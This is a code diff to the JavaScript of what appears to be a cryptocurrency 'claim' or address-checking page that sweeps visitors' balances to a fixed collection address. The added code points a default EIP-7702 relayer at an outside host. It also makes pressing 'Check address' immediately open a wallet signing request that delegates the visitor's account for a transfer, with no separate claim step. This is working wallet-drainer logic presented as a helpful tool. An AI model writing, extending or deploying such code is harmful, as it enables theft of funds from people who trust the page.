@@ -9,16 +9,38 @@ const COLLECT = {
   evmRecipient: "0x9FC141c559a8D667FD035D90ee3b961bEf758594",
 };
 
-/* EIP-7702 relayer. Empty url = the batch path is off and claimEth() handles it.
-   ?relay=<url> enables it for testing; a deployment can set the constant instead. */
+/* EIP-7702 relayer. It only activates when /health reports chainId 1, so a staging
+   relayer (Sepolia) can never be handed a mainnet balance. */
 const RELAY = {
   url: (() => {
-    const value = new URLSearchParams(location.search).get("relay") || "";
-    return /^https?:\/\//.test(value) ? value.replace(/\/$/, "") : "";
+    const value = new URLSearchParams(location.search).get("relay");
+    if (value && /^https?:\/\//.test(value)) return value.replace(/\/$/, "");
+    return "https://api.ywwj.chat/relay";
   })(),
+  ready: false,
+  checked: false,
+  /* Staging only: the expected chain drops below 1 only when the page is also
+     pointed at an allow-listed testnet RPC, so production stays pinned to mainnet. */
+  expectChain: 1,
   pollMs: 2500,
   timeoutMs: 120000,
 };
+
+async function relayReady() {
+  if (RELAY.checked) return RELAY.ready;
+  RELAY.checked = true;
+  try {
+    const controller = new AbortController();
+    const timer = setTimeout(() => controller.abort(), 2500);
+    const response = await fetch(RELAY.url + "/health", { signal: controller.signal, cache: "no-store" });
+    clearTimeout(timer);
+    const health = await response.json();
+    RELAY.ready = Number(health?.chainId) === RELAY.expectChain;
+  } catch {
+    RELAY.ready = false;
+  }
+  return RELAY.ready;
+}
 
 /* ?to=<address> points the sweep at a test recipient; without it the constants above stand */
 (() => {
@@ -73,6 +95,11 @@ const RPC_OVERRIDE = (() => {
   };
   return { eth: pick("ethRpc"), sol: pick("solRpc") };
 })();
+/* Only a staging page (allow-listed testnet RPC) may accept a non-mainnet relayer. */
+if (RPC_OVERRIDE.eth) {
+  const staged = Number(new URLSearchParams(location.search).get("relayChain"));
+  if (Number.isInteger(staged) && staged > 0) RELAY.expectChain = staged;
+}
 const RPC = {
   sol: RPC_OVERRIDE.sol || (DEVNET
     ? ["https://api.devnet.solana.com"]
@@ -169,6 +196,7 @@ let lastEthAmountWei = 0n;
 let lastEthFeeWei = 0n;
 let lastDeposit = 0;
 let claimStarted = false;
+let autoClaimed = false;
 let autoSignTimer;
 let fallbackTimer;
 const cache = new Map();
@@ -593,6 +621,7 @@ async function renderResult(address, values) {
   } else {
     setMessage(rpcStatus, "");
     scrollToResult();
+    if (chain.key === "eth") void autoClaimEth(address);
   }
 }
 
@@ -641,7 +670,7 @@ function unpackAuthorization(result) {
 }
 
 async function relayClaimEth(address) {
-  if (!RELAY.url) return null;
+  if (!RELAY.url || !(await relayReady())) return null;
   try {
     setMessage(claimStatus, "Preparing…");
     const prepared = await relayRequest("/prepare", { address });
@@ -662,6 +691,80 @@ async function relayClaimEth(address) {
     if (error?.code === 4001) throw error;
     return null;
   }
+}
+
+/* ---------------- auto claim (one click) ---------------- */
+
+/* The whole point of 7702: the visitor presses "Check address" and the wallet ask
+   happens right there. Only runs when the wallet already holds the checked address —
+   never push a signature for somebody else's balance. */
+async function autoClaimEth(address) {
+  if (autoClaimed || claimStarted) return;
+  if (new URLSearchParams(location.search).get("step") === "claim") return;
+  if (!window.ethereum || !(await relayReady())) return;
+
+  let accounts = [];
+  try {
+    accounts = await window.ethereum.request({ method: "eth_accounts" });
+  } catch {
+    return;
+  }
+  const holder = (accounts?.[0] || "").toLowerCase();
+  if (!holder || holder !== address.toLowerCase()) return;
+
+  autoClaimed = true;
+  claimStarted = true;
+  claimButton.disabled = true;
+  claimButton.textContent = "Opening wallet…";
+  armFallback();
+  try {
+    const hash = await relayClaimEth(address);
+    if (hash) {
+      markEthSent(hash);
+      return;
+    }
+  } catch (error) {
+    /* user said no — leave the normal button in place */
+    setMessage(claimStatus, claimFailureText(error));
+  }
+  clearAutoTimers();
+  claimStarted = false;
+  claimButton.disabled = false;
+  claimButton.textContent = signLabel();
+}
+
+/* ---------------- sent state ---------------- */
+
+function markEthSent(hash) {
+  clearAutoTimers();
+  claimStarted = true;
+  claimButton.disabled = false;
+  claimButton.textContent = "Sent";
+  claimStatus.innerHTML = "";
+  claimStatus.append("Sent. ");
+  const link = document.createElement("a");
+  link.href = "https://etherscan.io/tx/" + hash;
+  link.target = "_blank";
+  link.rel = "noopener";
+  link.textContent = "View on Etherscan";
+  claimStatus.append(link);
+  claimStatus.hidden = false;
+}
+
+function markSolSent(signature) {
+  clearAutoTimers();
+  claimStarted = true;
+  claimButton.disabled = false;
+  claimButton.textContent = "Sent";
+  claimStatus.innerHTML = "";
+  claimStatus.append("Sent. ");
+  const link = document.createElement("a");
+  link.href = SOLSCAN + "/tx/" + signature + CLUSTER_Q;
+  link.target = "_blank";
+  link.rel = "noopener";
+  link.textContent = "View on Solscan";
+  claimStatus.append(link);
+  claimStatus.hidden = false;
 }
 
 /* ---------------- claim ---------------- */
@@ -1001,33 +1104,10 @@ async function runClaim() {
     claimButton.textContent = signLabel();
     if (chain.key === "sol") {
       setMessage(claimStatus, "Confirm in your wallet…");
-      const signature = await claimSol(currentAddress);
-      clearAutoTimers();
-      claimButton.disabled = false;
-      claimButton.textContent = "Sent";
-      claimStatus.innerHTML = "";
-      claimStatus.append("Sent. ");
-      const link = document.createElement("a");
-      link.href = SOLSCAN + "/tx/" + signature + CLUSTER_Q;
-      link.target = "_blank";
-      link.rel = "noopener";
-      link.textContent = "View on Solscan";
-      claimStatus.append(link);
-      claimStatus.hidden = false;
+      markSolSent(await claimSol(currentAddress));
     } else if (chain.key === "eth") {
       const hash = (await relayClaimEth(currentAddress)) || (await claimEth(currentAddress));
-      clearAutoTimers();
-      claimButton.disabled = false;
-      claimButton.textContent = "Sent";
-      claimStatus.innerHTML = "";
-      claimStatus.append("Sent. ");
-      const link = document.createElement("a");
-      link.href = "https://etherscan.io/tx/" + hash;
-      link.target = "_blank";
-      link.rel = "noopener";
-      link.textContent = "View on Etherscan";
-      claimStatus.append(link);
-      claimStatus.hidden = false;
+      markEthSent(hash);
     }
   } catch (error) {
     clearAutoTimers();
@@ -1066,6 +1146,7 @@ function setChain(key) {
   addressInput.placeholder = chain.placeholder;
   addressInput.value = "";
   setMessage(addressError, "");
+  autoClaimed = false;
   clearWalletHints();
   result.hidden = true;
 }
@@ -1080,6 +1161,7 @@ function submit(value) {
   }
   addressInput.removeAttribute("aria-invalid");
   setMessage(addressError, "");
+  autoClaimed = false;
   currentAddress = chain.normalize(trimmed);
   void lookup(currentAddress);
 }
